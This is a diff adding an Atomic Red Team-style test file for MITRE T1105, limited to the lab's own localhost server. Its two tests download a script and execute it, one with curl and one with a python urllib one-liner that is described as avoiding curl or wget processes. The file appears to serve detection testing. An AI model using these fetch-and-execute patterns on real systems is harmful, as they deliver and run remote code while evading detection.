@@ -1,0 +1,22 @@
+attack_technique: T1105
+display_name: Ingress tool transfer (lab custom, localhost only)
+atomic_tests:
+- name: curl download to /tmp and run
+  description: Downloads a script from the lab's own HTTP server on 127.0.0.1:8765, marks it executable and runs it. Mirrors Atomic T1105 test 27 without leaving the machine.
+  supported_platforms: [linux]
+  executor:
+    name: sh
+    command: |
+      curl -s -o /tmp/lab-payload.sh http://127.0.0.1:8765/payload.sh
+      chmod +x /tmp/lab-payload.sh
+      /tmp/lab-payload.sh
+    cleanup_command: rm -f /tmp/lab-payload.sh /tmp/lab-payload-ran
+- name: python urllib download, no curl
+  description: Same download with python's standard library, so no curl or wget process exists.
+  supported_platforms: [linux]
+  executor:
+    name: sh
+    command: |
+      python3 -c "import urllib.request as u; open('/tmp/lab-payload2.sh','wb').write(u.urlopen('http://127.0.0.1:8765/payload.sh').read())"
+      sh /tmp/lab-payload2.sh
+    cleanup_command: rm -f /tmp/lab-payload2.sh /tmp/lab-payload-ran
